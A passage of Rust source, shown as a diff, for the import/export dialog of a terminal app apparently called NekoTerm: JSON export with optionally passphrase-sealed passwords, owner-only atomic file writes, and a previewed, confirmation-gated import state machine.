@@ -1,0 +1,1947 @@
+//! Import / export screen. Export writes the store's JSON document (optionally with the
+//! saved passwords sealed under a passphrase). Import always shows the store's dry-run
+//! report first and only then lets the user apply it: the file is read once at preview time
+//! and exactly those bytes and options are applied (changing anything throws the preview
+//! away), and anything that runs or types something, or points a bookmark somewhere else, needs
+//! an explicit extra confirmation. All file and database work runs through `app::bg`.
+
+use crate::app::{AppRequest, DialogKind, Services, describe_store_error, services};
+use crate::ui::list::virtual_list;
+use crate::ui::modal::{ModalKey, dialog_key, modal_frame};
+use crate::ui::palette::{self, Palette, hsla};
+use crate::ui::scroll::scroll_container;
+use crate::ui::text_field::{FieldEvent, TextField};
+use crate::ui::toast::ToastLevel;
+use crate::ui::widgets::{ButtonKind, button, checkbox, message, segment, segmented};
+use gpui::{
+    AnyElement, AppContext, Context, Entity, EventEmitter, FocusHandle, Focusable,
+    InteractiveElement, IntoElement, KeyDownEvent, ParentElement, PathPromptOptions, Render,
+    ScrollHandle, Styled, Subscription, UniformListScrollHandle, Window, div, px,
+};
+use nekoterm_store::Error as StoreError;
+use nekoterm_store::exchange::{Action, ExportOptions, ImportOptions, ImportReport, MergeStrategy};
+use std::path::{Path, PathBuf};
+use std::sync::Arc;
+use zeroize::Zeroizing;
+
+// ------------------------------------------------------------------ pure helpers
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum Detected {
+    NekoTerm {
+        has_secrets: bool,
+    },
+    /// Valid JSON that is not a NekoTerm export.
+    NotNekoTerm,
+    /// Not JSON at all (the parse error is shown).
+    NotJson(String),
+}
+
+impl Detected {
+    pub fn describe(&self) -> String {
+        match self {
+            Detected::NekoTerm { has_secrets: true } => {
+                "NekoTerm export, contains encrypted passwords".into()
+            }
+            Detected::NekoTerm { has_secrets: false } => "NekoTerm export".into(),
+            Detected::NotNekoTerm => "not a NekoTerm export".into(),
+            Detected::NotJson(e) => format!("not a JSON file ({e})"),
+        }
+    }
+}
+
+/// NekoTerm exports say `"format": "nekoterm-export"`; anything else is refused.
+pub fn detect_format(json: &str) -> Detected {
+    match serde_json::from_str::<serde_json::Value>(json) {
+        Err(e) => Detected::NotJson(e.to_string()),
+        Ok(v) => {
+            let is_neko =
+                v.get("format").and_then(|f| f.as_str()) == Some(nekoterm_store::exchange::FORMAT);
+            if is_neko {
+                Detected::NekoTerm {
+                    has_secrets: v.get("secrets").is_some_and(|s| !s.is_null()),
+                }
+            } else {
+                Detected::NotNekoTerm
+            }
+        }
+    }
+}
+
+/// UTC calendar date of a unix time (days-from-civil inverse, Hinnant).
+pub fn civil_from_unix(secs: i64) -> (i32, u32, u32) {
+    let z = secs.div_euclid(86_400) + 719_468;
+    let era = z.div_euclid(146_097);
+    let doe = z.rem_euclid(146_097);
+    let yoe = (doe - doe / 1460 + doe / 36_524 - doe / 146_096) / 365;
+    let y = yoe + era * 400;
+    let doy = doe - (365 * yoe + yoe / 4 - yoe / 100);
+    let mp = (5 * doy + 2) / 153;
+    let d = (doy - (153 * mp + 2) / 5 + 1) as u32;
+    let m = if mp < 10 { mp + 3 } else { mp - 9 } as u32;
+    ((y + i64::from(m <= 2)) as i32, m, d)
+}
+
+pub fn default_export_name(y: i32, m: u32, d: u32) -> String {
+    format!("nekoterm-export-{y:04}{m:02}{d:02}.json")
+}
+
+/// `<dir>/nekoterm-export-<yyyymmdd>.json` for the given unix time.
+pub fn default_export_path(dir: &Path, unix_secs: i64) -> PathBuf {
+    let (y, m, d) = civil_from_unix(unix_secs);
+    dir.join(default_export_name(y, m, d))
+}
+
+fn now_secs() -> i64 {
+    std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map_or(0, |d| d.as_secs() as i64)
+}
+
+pub fn strategy_label(s: MergeStrategy) -> &'static str {
+    match s {
+        MergeStrategy::Skip => "Skip",
+        MergeStrategy::Overwrite => "Overwrite",
+        MergeStrategy::Duplicate => "Duplicate",
+    }
+}
+
+pub fn strategy_explain(s: MergeStrategy) -> &'static str {
+    match s {
+        MergeStrategy::Skip => {
+            "Items that already exist (same id) are kept as they are; the imported copy is ignored."
+        }
+        MergeStrategy::Overwrite => {
+            "Items that already exist (same id) are replaced by the imported ones."
+        }
+        MergeStrategy::Duplicate => {
+            "Items that already exist (same id) are imported again as new copies."
+        }
+    }
+}
+
+pub fn action_label(a: Action) -> &'static str {
+    match a {
+        Action::Created => "new",
+        Action::Updated => "updated",
+        Action::Skipped => "skipped",
+        Action::Duplicated => "copy",
+        Action::Invalid => "invalid",
+    }
+}
+
+/// One line per kind with changes, for the report header.
+pub fn summarize(r: &ImportReport) -> Vec<String> {
+    let mut out = Vec::new();
+    for (name, c) in [
+        ("Groups", r.groups),
+        ("Bookmarks", r.bookmarks),
+        ("Themes", r.themes),
+        ("Settings", r.settings),
+    ] {
+        if c.created + c.updated + c.skipped + c.duplicated == 0 {
+            continue;
+        }
+        out.push(format!(
+            "{name}: {} new, {} updated, {} copied, {} skipped",
+            c.created, c.updated, c.duplicated, c.skipped
+        ));
+    }
+    if r.secrets_imported > 0 {
+        out.push(format!("Saved passwords: {}", r.secrets_imported));
+    }
+    if !r.secrets_dropped.is_empty() {
+        out.push(format!(
+            "Saved passwords removed because their bookmark points somewhere else: {}",
+            r.secrets_dropped.len()
+        ));
+    }
+    if out.is_empty() {
+        out.push("Nothing to import.".into());
+    }
+    out
+}
+
+/// What the user must read and confirm before importing: bookmarks that run or type something,
+/// and bookmarks that will point somewhere else. Empty when the import needs no extra confirmation.
+pub fn confirmation_lines(r: &ImportReport) -> Vec<String> {
+    let mut out = Vec::new();
+    for x in &r.risky {
+        out.push(format!("\"{}\" will use a {}", x.title, x.what.label()));
+    }
+    for h in &r.host_changes {
+        out.push(format!(
+            "\"{}\" will point to {} instead of {}",
+            h.title, h.new, h.old
+        ));
+    }
+    out
+}
+
+/// One-line totals for the toast after a real import.
+pub fn toast_text(r: &ImportReport) -> String {
+    format!(
+        "Imported {} bookmark(s), {} group(s), {} theme(s){}",
+        r.bookmarks.created + r.bookmarks.updated + r.bookmarks.duplicated,
+        r.groups.created + r.groups.updated + r.groups.duplicated,
+        r.themes.created + r.themes.updated + r.themes.duplicated,
+        if r.warnings.is_empty() {
+            String::new()
+        } else {
+            format!(" ({} warning(s))", r.warnings.len())
+        }
+    )
+}
+
+/// The import state machine: one enum, no loose flags.
+#[derive(Clone, Debug, PartialEq)]
+pub enum ImportState {
+    Idle,
+    Previewing,
+    Previewed(Box<ImportReport>),
+    Importing,
+    Done(Box<ImportReport>),
+    Failed(String),
+}
+
+#[derive(Clone, Debug, PartialEq)]
+pub enum ImportEvent {
+    PreviewStarted,
+    PreviewOk(Box<ImportReport>),
+    ImportStarted,
+    ImportOk(Box<ImportReport>),
+    Failed(String),
+    /// Any option (file, format, strategy, passphrase, ...) changed.
+    OptionsChanged,
+    /// A preview finished after an option changed while it ran: its result is for options that are
+    /// no longer shown, so it is thrown away.
+    Discard,
+}
+
+pub fn transition(s: ImportState, e: ImportEvent) -> ImportState {
+    use ImportEvent as E;
+    use ImportState as S;
+    match (s, e) {
+        (S::Idle | S::Previewed(_) | S::Done(_) | S::Failed(_), E::PreviewStarted) => S::Previewing,
+        (S::Previewing, E::PreviewOk(r)) => S::Previewed(r),
+        (S::Previewed(_), E::ImportStarted) => S::Importing,
+        (S::Importing, E::ImportOk(r)) => S::Done(r),
+        (S::Previewing | S::Importing, E::Failed(m)) => S::Failed(m),
+        (S::Previewed(_) | S::Done(_) | S::Failed(_), E::OptionsChanged) => S::Idle,
+        (S::Previewing, E::Discard) => S::Idle,
+        // Everything else is not allowed: the state stays as it is (a busy state ignores option edits).
+        (s, _) => s,
+    }
+}
+
+impl ImportState {
+    pub fn busy(&self) -> bool {
+        matches!(self, ImportState::Previewing | ImportState::Importing)
+    }
+    pub fn can_import(&self) -> bool {
+        matches!(self, ImportState::Previewed(_))
+    }
+    /// May the Import button act? A preview that lists commands, typed input or moved hosts also
+    /// needs the user's explicit confirmation.
+    pub fn may_apply(&self, confirmed: bool) -> bool {
+        match self {
+            ImportState::Previewed(r) => !r.needs_confirmation() || confirmed,
+            _ => false,
+        }
+    }
+}
+
+/// A failure shown inline. `locked` offers the Unlock button.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct OpError {
+    pub text: String,
+    pub locked: bool,
+    /// The export target already exists (the user may choose to overwrite it).
+    pub exists: bool,
+}
+
+impl OpError {
+    fn plain(t: impl Into<String>) -> OpError {
+        OpError {
+            text: t.into(),
+            locked: false,
+            exists: false,
+        }
+    }
+}
+
+impl From<StoreError> for OpError {
+    fn from(e: StoreError) -> OpError {
+        let locked = matches!(
+            e,
+            StoreError::VaultLocked | StoreError::VaultNotInitialised | StoreError::VaultChanged
+        );
+        let text = match &e {
+            StoreError::BadExport(m) => format!("This file cannot be imported: {m}"),
+            StoreError::WrongPassword => {
+                "Wrong passphrase for the saved passwords in this file.".to_string()
+            }
+            other => describe_store_error(other),
+        };
+        OpError {
+            text,
+            locked,
+            exists: false,
+        }
+    }
+}
+
+const MAX_FILE: u64 = 256 * 1024 * 1024;
+
+fn read_file(path: &Path) -> Result<String, OpError> {
+    let md = std::fs::metadata(path)
+        .map_err(|e| OpError::plain(format!("Cannot read {}: {e}", path.display())))?;
+    if md.len() > MAX_FILE {
+        return Err(OpError::plain(
+            "That file is larger than 256 MB; it is not an export.",
+        ));
+    }
+    std::fs::read_to_string(path)
+        .map_err(|e| OpError::plain(format!("Cannot read {}: {e}", path.display())))
+}
+
+/// Create a new file with owner-only permissions where the platform has them.
+#[cfg(unix)]
+fn create_private(path: &Path, bytes: &[u8]) -> std::io::Result<()> {
+    use std::io::Write;
+    use std::os::unix::fs::OpenOptionsExt;
+    let mut f = std::fs::OpenOptions::new()
+        .write(true)
+        .create_new(true)
+        .mode(0o600)
+        .open(path)?;
+    f.write_all(bytes)?;
+    f.sync_all()
+}
+
+#[cfg(not(unix))]
+fn create_private(path: &Path, bytes: &[u8]) -> std::io::Result<()> {
+    use std::io::Write;
+    let mut f = std::fs::OpenOptions::new()
+        .write(true)
+        .create_new(true)
+        .open(path)?;
+    f.write_all(bytes)?;
+    f.sync_all()
+}
+
+/// Are these the same file (hard links and symlinks included)?
+#[cfg(unix)]
+fn same_file(a: &Path, b: &Path) -> bool {
+    use std::os::unix::fs::MetadataExt;
+    match (std::fs::metadata(a), std::fs::metadata(b)) {
+        (Ok(x), Ok(y)) => x.dev() == y.dev() && x.ino() == y.ino(),
+        _ => false,
+    }
+}
+
+#[cfg(not(unix))]
+fn same_file(_a: &Path, _b: &Path) -> bool {
+    false
+}
+
+fn resolved(p: &Path) -> PathBuf {
+    let abs = std::path::absolute(p).unwrap_or_else(|_| p.to_path_buf());
+    if let Ok(c) = abs.canonicalize() {
+        return c;
+    }
+    match (abs.parent(), abs.file_name()) {
+        (Some(dir), Some(name)) => dir.canonicalize().map(|d| d.join(name)).unwrap_or(abs),
+        _ => abs,
+    }
+}
+
+/// Is `path` the live database or one of its side files? Exporting onto it would destroy the data.
+pub fn is_live_database(path: &Path, db: &Path) -> bool {
+    let target = resolved(path);
+    let db_resolved = resolved(db);
+    let mut candidates = vec![db_resolved.clone()];
+    for suffix in ["-wal", "-shm", "-journal"] {
+        let mut name = db_resolved.as_os_str().to_os_string();
+        name.push(suffix);
+        candidates.push(PathBuf::from(name));
+    }
+    candidates.contains(&target) || candidates.iter().any(|c| same_file(c, &target))
+}
+
+/// Write `bytes` to `path` through a temporary file created `0600` in the same directory and
+/// renamed over the target, so the result is owner-only even when the file existed before
+/// (with any mode) and a failure never leaves half a file behind.
+fn write_private(path: &Path, bytes: &[u8]) -> std::io::Result<()> {
+    let parent = path.parent().filter(|p| !p.as_os_str().is_empty());
+    if let Some(parent) = parent {
+        std::fs::create_dir_all(parent)?;
+    }
+    let dir = parent.unwrap_or_else(|| Path::new("."));
+    let name = path
+        .file_name()
+        .map(|n| n.to_string_lossy().to_string())
+        .unwrap_or_else(|| "export".into());
+    let tmp = dir.join(format!(".{name}.{}.tmp", std::process::id()));
+    let _ = std::fs::remove_file(&tmp);
+    create_private(&tmp, bytes)?;
+    std::fs::rename(&tmp, path).inspect_err(|_| {
+        let _ = std::fs::remove_file(&tmp);
+    })
+}
+
+/// BLOCKING. Returns the number of bookmarks written. Refuses the live database, and an existing
+/// file unless `overwrite` (the error then has `exists` set so the dialog can ask).
+#[cfg(test)]
+pub fn run_export(
+    svc: &Services,
+    path: &Path,
+    passphrase: Option<&str>,
+    overwrite: bool,
+) -> Result<usize, OpError> {
+    run_export_report(svc, path, passphrase, overwrite).map(|(n, _)| n)
+}
+
+/// As [`run_export`], also returning how many saved secrets were left out because nothing proves
+/// which address they belong to (they are never copied into a file, see `nekoterm_store::binding`).
+pub fn run_export_report(
+    svc: &Services,
+    path: &Path,
+    passphrase: Option<&str>,
+    overwrite: bool,
+) -> Result<(usize, usize), OpError> {
+    let store = svc.store();
+    if let Some(db) = store.path()
+        && is_live_database(path, db)
+    {
+        return Err(OpError::plain(
+            "That is the NekoTerm database itself. Choose another file.",
+        ));
+    }
+    if let Ok(md) = std::fs::symlink_metadata(path) {
+        if md.is_dir() {
+            return Err(OpError::plain(format!(
+                "{} is a folder. Choose a file name.",
+                path.display()
+            )));
+        }
+        if !overwrite {
+            return Err(OpError {
+                text: format!("{} already exists.", path.display()),
+                locked: false,
+                exists: true,
+            });
+        }
+    }
+    let (doc, skipped) = match passphrase {
+        Some(pass) => {
+            let secrets = svc.secret_store()?;
+            store.export_with_report(&ExportOptions {
+                secrets: Some((&*secrets, pass)),
+                ..Default::default()
+            })?
+        }
+        None => store.export_with_report(&ExportOptions::default())?,
+    };
+    let n = doc.bookmarks.len();
+    let json = Zeroizing::new(serde_json::to_string_pretty(&doc).map_err(StoreError::from)?);
+    write_private(path, json.as_bytes())
+        .map_err(|e| OpError::plain(format!("Cannot write {}: {e}", path.display())))?;
+    Ok((n, skipped.len()))
+}
+
+/// What the user chose on the import screen.
+pub struct ImportRequest {
+    pub path: PathBuf,
+    pub strategy: MergeStrategy,
+    pub include_settings: bool,
+    pub include_passwords: bool,
+    pub passphrase: Zeroizing<String>,
+}
+
+/// The exact bytes and options a preview ran with. The import applies this, never a re-read
+/// file or the current state of the form.
+pub struct ImportInput {
+    pub json: Zeroizing<String>,
+    pub strategy: MergeStrategy,
+    pub include_settings: bool,
+    pub include_passwords: bool,
+    pub passphrase: Zeroizing<String>,
+    pub detected: Detected,
+}
+
+/// BLOCKING. Read the file once and keep it with the options.
+pub fn load_import(req: &ImportRequest) -> Result<ImportInput, OpError> {
+    let json = Zeroizing::new(read_file(&req.path)?);
+    let detected = detect_format(&json);
+    if !matches!(detected, Detected::NekoTerm { .. }) {
+        return Err(OpError::plain(format!(
+            "This file is {}.",
+            detected.describe()
+        )));
+    }
+    Ok(ImportInput {
+        json,
+        strategy: req.strategy,
+        include_settings: req.include_settings,
+        include_passwords: req.include_passwords,
+        passphrase: Zeroizing::new(req.passphrase.to_string()),
+        detected,
+    })
+}
+
+/// BLOCKING. Run the import over `input`. A real run passes the confirmed preview as `expect`:
+/// the store applies it only if it still does exactly what was previewed.
+pub fn run_import(
+    svc: &Services,
+    input: &ImportInput,
+    dry_run: bool,
+    expect: Option<&ImportReport>,
+) -> Result<ImportReport, OpError> {
+    // The store is passed even when passwords are not being imported: an Overwrite that moves a
+    // bookmark must also purge the old host's secret from an external backend (nekoterm_store::binding
+    // already makes it unusable; this removes it and reports it). Unavailable then is not an error.
+    let secrets = if input.include_passwords {
+        Some(svc.secret_store()?)
+    } else {
+        svc.secret_store().ok()
+    };
+    let pass = (!input.passphrase.is_empty()).then(|| input.passphrase.as_str());
+    let opts = ImportOptions {
+        strategy: input.strategy,
+        dry_run,
+        passphrase: if input.include_passwords { pass } else { None },
+        secrets: secrets.as_deref(),
+        include_settings: input.include_settings,
+        expect,
+    };
+    Ok(svc.store().import_json(&input.json, &opts)?)
+}
+
+/// BLOCKING.
+pub fn run_inspect(path: &Path) -> Result<Detected, OpError> {
+    Ok(detect_format(&read_file(path)?))
+}
+
+// ------------------------------------------------------------------------ dialog
+
+#[derive(Clone, Copy, PartialEq, Eq)]
+enum Tab {
+    Export,
+    Import,
+}
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+enum ExportState {
+    Idle,
+    Working,
+    Done(String),
+    Failed(OpError),
+}
+
+pub struct ImportExportDialog {
+    tab: Tab,
+    export_path: Entity<TextField>,
+    export_pass: Entity<TextField>,
+    export_pass2: Entity<TextField>,
+    export_secrets: bool,
+    export_state: ExportState,
+    import_path: Entity<TextField>,
+    import_pass: Entity<TextField>,
+    strategy: MergeStrategy,
+    include_settings: bool,
+    include_passwords: bool,
+    detected: Option<Detected>,
+    /// The bytes and options the shown preview ran with; the import applies exactly these.
+    preview_input: Option<Arc<ImportInput>>,
+    /// The user ticked "I have read this" for a preview that needs it.
+    confirmed: bool,
+    state: ImportState,
+    /// Bumped by every option change; a preview whose generation is not current is discarded.
+    options_gen: u64,
+    error: Option<OpError>,
+    changes_list: UniformListScrollHandle,
+    warn_scroll: ScrollHandle,
+    body_scroll: ScrollHandle,
+    focus: FocusHandle,
+    /// Bumped by every edit of the path; a pending look into the file that is not current is dropped.
+    inspect_gen: u64,
+    _inspect_task: Option<gpui::Task<()>>,
+    /// Where the "Preview" heading was drawn last, and whether the next frame should bring it into view.
+    heading_bounds: std::rc::Rc<std::cell::Cell<Option<gpui::Bounds<gpui::Pixels>>>>,
+    scroll_to_heading: std::rc::Rc<std::cell::Cell<bool>>,
+    _subs: Vec<Subscription>,
+}
+
+impl EventEmitter<AppRequest> for ImportExportDialog {}
+
+impl Focusable for ImportExportDialog {
+    fn focus_handle(&self, _cx: &gpui::App) -> FocusHandle {
+        self.focus.clone()
+    }
+}
+
+const ROW_H: f32 = 22.0;
+
+impl ImportExportDialog {
+    pub fn new(window: &mut Window, cx: &mut Context<Self>) -> ImportExportDialog {
+        let dir = nekoterm_store::default_export_dir();
+        let default_path = default_export_path(&dir, now_secs())
+            .to_string_lossy()
+            .to_string();
+        let export_path = cx.new(|cx| TextField::new("export-path", cx).with_text(&default_path));
+        let export_pass = cx.new(|cx| {
+            TextField::new("export-pass", cx)
+                .masked()
+                .placeholder("Passphrase for the saved passwords")
+        });
+        let export_pass2 = cx.new(|cx| {
+            TextField::new("export-pass2", cx)
+                .masked()
+                .placeholder("Repeat the passphrase")
+        });
+        let import_path = cx
+            .new(|cx| TextField::new("import-path", cx).placeholder("Path of the file to import"));
+        let import_pass = cx.new(|cx| {
+            TextField::new("import-pass", cx)
+                .masked()
+                .placeholder("Passphrase of the saved passwords in the file")
+        });
+        let mut subs = Vec::new();
+        for f in [&export_path, &export_pass, &export_pass2] {
+            subs.push(cx.subscribe_in(
+                f,
+                window,
+                |this, _f, ev: &FieldEvent, window, cx| match ev {
+                    FieldEvent::Changed => {
+                        if !matches!(this.export_state, ExportState::Working) {
+                            this.export_state = ExportState::Idle;
+                        }
+                        cx.notify();
+                    }
+                    FieldEvent::Submit => this.start_export(false, window, cx),
+                    FieldEvent::Cancel => cx.emit(AppRequest::CloseDialog),
+                },
+            ));
+        }
+        subs.push(cx.subscribe_in(
+            &import_path,
+            window,
+            |this, _f, ev: &FieldEvent, window, cx| match ev {
+                FieldEvent::Changed => {
+                    this.detected = None;
+                    this.options_changed(cx);
+                    // Look into the file once typing pauses, so the passphrase field is there (when the file
+                    // holds saved passwords) before the first preview, not only after it has complained.
+                    this.schedule_inspect(window, cx);
+                }
+                FieldEvent::Submit => this.inspect(window, cx, false),
+                FieldEvent::Cancel => cx.emit(AppRequest::CloseDialog),
+            },
+        ));
+        subs.push(cx.subscribe_in(
+            &import_pass,
+            window,
+            |this, _f, ev: &FieldEvent, window, cx| match ev {
+                FieldEvent::Changed => this.options_changed(cx),
+                FieldEvent::Submit => this.start_preview(window, cx),
+                FieldEvent::Cancel => cx.emit(AppRequest::CloseDialog),
+            },
+        ));
+        let d = ImportExportDialog {
+            tab: Tab::Export,
+            export_path,
+            export_pass,
+            export_pass2,
+            export_secrets: false,
+            export_state: ExportState::Idle,
+            import_path,
+            import_pass,
+            strategy: MergeStrategy::Skip,
+            include_settings: true,
+            include_passwords: true,
+            detected: None,
+            preview_input: None,
+            confirmed: false,
+            state: ImportState::Idle,
+            options_gen: 0,
+            error: None,
+            changes_list: UniformListScrollHandle::new(),
+            warn_scroll: ScrollHandle::new(),
+            body_scroll: ScrollHandle::new(),
+            focus: cx.focus_handle(),
+            inspect_gen: 0,
+            _inspect_task: None,
+            heading_bounds: Default::default(),
+            scroll_to_heading: Default::default(),
+            _subs: subs,
+        };
+        d.export_path.update(cx, |f, _| f.focus(window));
+        d
+    }
+
+    /// Any option changed: the preview (and the bytes it ran with, and the confirmation) is void.
+    fn options_changed(&mut self, cx: &mut Context<Self>) {
+        self.options_gen = self.options_gen.wrapping_add(1);
+        let busy = self.state.busy();
+        self.state = transition(
+            std::mem::replace(&mut self.state, ImportState::Idle),
+            ImportEvent::OptionsChanged,
+        );
+        if !busy {
+            self.preview_input = None;
+            self.confirmed = false;
+        }
+        self.error = None;
+        cx.notify();
+    }
+
+    fn send(&mut self, e: ImportEvent) {
+        self.state = transition(std::mem::replace(&mut self.state, ImportState::Idle), e);
+    }
+
+    fn open_unlock(&mut self, cx: &mut Context<Self>) {
+        cx.emit(AppRequest::Open(DialogKind::Unlock {
+            reason: "Saved passwords are needed for this operation.".into(),
+        }));
+    }
+
+    /// Called by the root after the unlock dialog succeeded: clear the "locked" error.
+    pub fn vault_unlocked(&mut self, cx: &mut Context<Self>) {
+        self.error = None;
+        if matches!(
+            self.export_state,
+            ExportState::Failed(OpError { locked: true, .. })
+        ) {
+            self.export_state = ExportState::Idle;
+        }
+        if matches!(self.state, ImportState::Failed(_)) {
+            self.state = ImportState::Idle;
+        }
+        cx.notify();
+    }
+
+    // -------------------------------------------------------------- export
+
+    fn start_export(&mut self, overwrite: bool, window: &mut Window, cx: &mut Context<Self>) {
+        if matches!(self.export_state, ExportState::Working) {
+            return;
+        }
+        let path = self.export_path.read(cx).text().trim().to_string();
+        if path.is_empty() {
+            self.export_state =
+                ExportState::Failed(OpError::plain("Choose where to save the export."));
+            cx.notify();
+            return;
+        }
+        let pass = if self.export_secrets {
+            let p = Zeroizing::new(self.export_pass.read(cx).text().to_string());
+            let p2 = Zeroizing::new(self.export_pass2.read(cx).text().to_string());
+            if p.chars().count() < 8 {
+                self.export_state = ExportState::Failed(OpError::plain(
+                    "The passphrase needs at least 8 characters.",
+                ));
+                cx.notify();
+                return;
+            }
+            if *p != *p2 {
+                self.export_state =
+                    ExportState::Failed(OpError::plain("The two passphrase entries do not match."));
+                cx.notify();
+                return;
+            }
+            Some(p)
+        } else {
+            None
+        };
+        let Some(svc) = services(cx) else {
+            self.export_state = ExportState::Failed(OpError::plain("The data store is not open."));
+            cx.notify();
+            return;
+        };
+        self.export_state = ExportState::Working;
+        let p = PathBuf::from(path);
+        let shown = p.display().to_string();
+        crate::app::bg_in(
+            window,
+            cx,
+            move || run_export_report(&svc, &p, pass.as_ref().map(|s| s.as_str()), overwrite),
+            move |this, r, _w, cx| {
+                this.export_state = match r {
+                    Ok((n, 0)) => ExportState::Done(format!("Exported {n} bookmark(s) to {shown}")),
+                    Ok((n, left_out)) => ExportState::Done(format!(
+                        "Exported {n} bookmark(s) to {shown}. {left_out} saved password(s) were left out: they cannot be used for the address their bookmark has now. Enter them again in the bookmark and export again to include them."
+                    )),
+                    Err(e) => ExportState::Failed(e),
+                };
+                if matches!(this.export_state, ExportState::Done(_)) {
+                    this.export_pass
+                        .update(cx, |f, cx| drop(Zeroizing::new(f.take_text(cx))));
+                    this.export_pass2
+                        .update(cx, |f, cx| drop(Zeroizing::new(f.take_text(cx))));
+                }
+                cx.notify();
+            },
+        );
+        cx.notify();
+    }
+
+    // -------------------------------------------------------------- import
+
+    fn browse(&mut self, window: &mut Window, cx: &mut Context<Self>) {
+        let rx = cx.prompt_for_paths(PathPromptOptions {
+            files: true,
+            directories: false,
+            multiple: false,
+            prompt: Some("Import".into()),
+        });
+        cx.spawn_in(window, async move |this, cx| {
+            // A missing portal or a cancelled dialog leaves the path field as it was.
+            if let Ok(Ok(Some(paths))) = rx.await
+                && let Some(p) = paths.into_iter().next()
+            {
+                let _ = this.update_in(cx, |d, window, cx| {
+                    let s = p.to_string_lossy().to_string();
+                    d.import_path.update(cx, |f, cx| f.set_text(&s, cx));
+                    d.options_changed(cx);
+                    d.inspect(window, cx, false);
+                });
+            }
+        })
+        .detach();
+    }
+
+    /// Look into the file named in the path field a moment after the last edit.
+    fn schedule_inspect(&mut self, window: &mut Window, cx: &mut Context<Self>) {
+        self.inspect_gen = self.inspect_gen.wrapping_add(1);
+        let g = self.inspect_gen;
+        self._inspect_task = Some(cx.spawn_in(window, async move |this, cx| {
+            cx.background_executor()
+                .timer(std::time::Duration::from_millis(350))
+                .await;
+            let _ = this.update_in(cx, |d, window, cx| {
+                if d.inspect_gen == g {
+                    d.inspect(window, cx, true);
+                }
+            });
+        }));
+    }
+
+    /// `quiet`: the path may be half typed, so a file that cannot be read says nothing yet.
+    fn inspect(&mut self, window: &mut Window, cx: &mut Context<Self>, quiet: bool) {
+        let path = PathBuf::from(self.import_path.read(cx).text().trim());
+        if path.as_os_str().is_empty() {
+            return;
+        }
+        let ran_for = self.inspect_gen;
+        crate::app::bg_in(
+            window,
+            cx,
+            move || run_inspect(&path),
+            move |this, r, _w, cx| {
+                // The path was edited again while the file was being read: this answer is for another file.
+                if quiet && this.inspect_gen != ran_for {
+                    return;
+                }
+                match r {
+                    Ok(d) => {
+                        this.detected = Some(d);
+                        this.error = None;
+                    }
+                    Err(_) if quiet => this.detected = None,
+                    Err(e) => this.error = Some(e),
+                }
+                cx.notify();
+            },
+        );
+    }
+
+    fn needs_passphrase(&self) -> bool {
+        self.include_passwords
+            && matches!(
+                self.detected,
+                Some(Detected::NekoTerm { has_secrets: true })
+            )
+    }
+
+    fn request(&self, cx: &gpui::App) -> ImportRequest {
+        ImportRequest {
+            path: PathBuf::from(self.import_path.read(cx).text().trim()),
+            strategy: self.strategy,
+            include_settings: self.include_settings,
+            include_passwords: self.include_passwords,
+            passphrase: Zeroizing::new(self.import_pass.read(cx).text().to_string()),
+        }
+    }
+
+    fn start_preview(&mut self, window: &mut Window, cx: &mut Context<Self>) {
+        if self.state.busy() {
+            return;
+        }
+        if self.import_path.read(cx).text().trim().is_empty() {
+            self.error = Some(OpError::plain("Choose the file to import."));
+            cx.notify();
+            return;
+        }
+        if self.needs_passphrase() && self.import_pass.read(cx).text().is_empty() {
+            self.error = Some(OpError::plain(
+                "This file contains saved passwords: enter the passphrase it was exported with, or untick \"Import saved passwords\".",
+            ));
+            cx.notify();
+            return;
+        }
+        let Some(svc) = services(cx) else {
+            self.error = Some(OpError::plain("The data store is not open."));
+            cx.notify();
+            return;
+        };
+        self.error = None;
+        self.confirmed = false;
+        self.preview_input = None;
+        self.send(ImportEvent::PreviewStarted);
+        let req = self.request(cx);
+        let ran_with = self.options_gen;
+        crate::app::bg_in(
+            window,
+            cx,
+            move || {
+                let input = load_import(&req)?;
+                let report = run_import(&svc, &input, true, None)?;
+                Ok::<_, OpError>((Arc::new(input), report))
+            },
+            move |this, r, _w, cx| {
+                // An option changed while the file was being checked: this result is for options that
+                // are no longer shown. Throw it away rather than show it, or apply it, under the new ones.
+                if this.options_gen != ran_with {
+                    this.send(ImportEvent::Discard);
+                    this.preview_input = None;
+                    this.error = Some(OpError::plain(
+                        "An option changed while the file was being checked, so that result was discarded. Check the file again.",
+                    ));
+                    cx.notify();
+                    return;
+                }
+                match r {
+                    Ok((input, report)) => {
+                        this.detected = Some(input.detected.clone());
+                        this.preview_input = Some(input);
+                        this.send(ImportEvent::PreviewOk(Box::new(report)));
+                        // Bring the heading of the result into view, no further: the box opens where it was.
+                        this.scroll_to_heading.set(true);
+                    }
+                    Err(e) => {
+                        this.send(ImportEvent::Failed(e.text.clone()));
+                        this.error = Some(e);
+                    }
+                }
+                cx.notify();
+            },
+        );
+        cx.notify();
+    }
+
+    fn start_import(&mut self, window: &mut Window, cx: &mut Context<Self>) {
+        if !self.state.may_apply(self.confirmed) {
+            return;
+        }
+        let (ImportState::Previewed(expected), Some(input)) =
+            (&self.state, self.preview_input.clone())
+        else {
+            return;
+        };
+        let expected = expected.clone();
+        let Some(svc) = services(cx) else { return };
+        self.error = None;
+        self.send(ImportEvent::ImportStarted);
+        crate::app::bg_in(
+            window,
+            cx,
+            move || run_import(&svc, &input, false, Some(&expected)),
+            |this, r, _w, cx| {
+                match r {
+                    Ok(report) => {
+                        cx.emit(AppRequest::BookmarksChanged);
+                        cx.emit(AppRequest::ThemesChanged);
+                        cx.emit(AppRequest::Toast(ToastLevel::Success, toast_text(&report)));
+                        this.import_pass
+                            .update(cx, |f, cx| drop(Zeroizing::new(f.take_text(cx))));
+                        this.preview_input = None;
+                        this.confirmed = false;
+                        this.send(ImportEvent::ImportOk(Box::new(report)));
+                    }
+                    Err(e) => {
+                        this.send(ImportEvent::Failed(e.text.clone()));
+                        this.error = Some(e);
+                    }
+                }
+                cx.notify();
+            },
+        );
+        cx.notify();
+    }
+
+    fn report_of(&self) -> Option<(&ImportReport, bool)> {
+        match &self.state {
+            ImportState::Previewed(r) => Some((r, false)),
+            ImportState::Done(r) => Some((r, true)),
+            _ => None,
+        }
+    }
+
+    fn change_rows(
+        &mut self,
+        range: std::ops::Range<usize>,
+        cx: &mut Context<Self>,
+    ) -> Vec<AnyElement> {
+        let p = palette::current(cx);
+        let Some((report, _)) = self.report_of() else {
+            return Vec::new();
+        };
+        range
